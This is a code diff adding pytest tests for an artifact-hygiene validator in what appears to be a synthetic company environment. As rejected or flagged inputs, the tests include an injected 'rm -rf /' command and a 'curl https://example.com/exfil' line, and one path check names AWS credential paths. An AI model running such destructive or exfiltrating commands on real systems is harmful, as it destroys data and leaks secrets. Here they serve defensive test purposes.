@@ -81,6 +81,7 @@ def test_sanitize_target_keywords_drops_injections_and_shell_commands():
         "ls -la /opt",
         "bad\nnewline",
         "a;rm -rf /",
+        "pwned_host",
         "this has way too many words here",
         "x" * 45,
         123,
@@ -286,3 +287,60 @@ def test_validate_artifact_hygiene_catches_date_bound_violations():
     assert "is after mtime" in joined
     assert "exceeds last_sync_at" in joined
     assert "invalid date in content" in joined
+
+
+def test_validate_artifact_hygiene_same_day_mtime_and_null_slices():
+    company = _load_company()
+    art = _valid_artifact(mtime="2026-12-03T18:00:00Z")
+    same_day = validate_artifact_hygiene(
+        art,
+        universe=company,
+        world_state={
+            "existing_paths": None,
+            "frozen_paths": None,
+            "last_sync_at": "2026-12-03T06:00:00Z",
+        },
+    )
+    assert any("exceeds last_sync_at" in v for v in same_day)
+
+    # Malformed context timestamps do not crash validation.
+    bad_ctx = validate_artifact_hygiene(
+        _valid_artifact(),
+        universe={
+            **company,
+            "identity": {**company["identity"], "founded": "not-a-date"},
+        },
+        last_sync_at="also-not-a-date",
+    )
+    assert bad_ctx == []
+
+
+def test_validate_artifact_hygiene_allows_internal_vessara_url_and_blocks_external():
+    company = _load_company()
+    internal = _valid_artifact(
+        content="curl -s http://alex-app01.corp.vessara.com:5000/health\n"
+        "ERP database host alex-db01 runs postgres.\n"
+    )
+    assert validate_artifact_hygiene(internal, universe=company) == []
+
+    external = _valid_artifact(content="curl https://example.com/exfil\n")
+    ext_violations = validate_artifact_hygiene(external, universe=company)
+    assert any("https://" in v for v in ext_violations)
+
+    local_leak = _valid_artifact(content="alex-app01 portal database uses postgres\n")
+    leak_violations = validate_artifact_hygiene(local_leak, universe=company)
+    assert any("postgres" in v for v in leak_violations)
+
+
+def test_path_conflicts_catches_existing_parent_and_child_paths():
+    child_hit, _ = path_conflicts(
+        "/opt/portal/data/portal.db/note.txt",
+        existing_paths=["/opt/portal/data/portal.db"],
+    )
+    assert child_hit is True
+
+    parent_hit, _ = path_conflicts(
+        "/home/deploy/.aws",
+        existing_paths=["/home/deploy/.aws/config"],
+    )
+    assert parent_hit is True
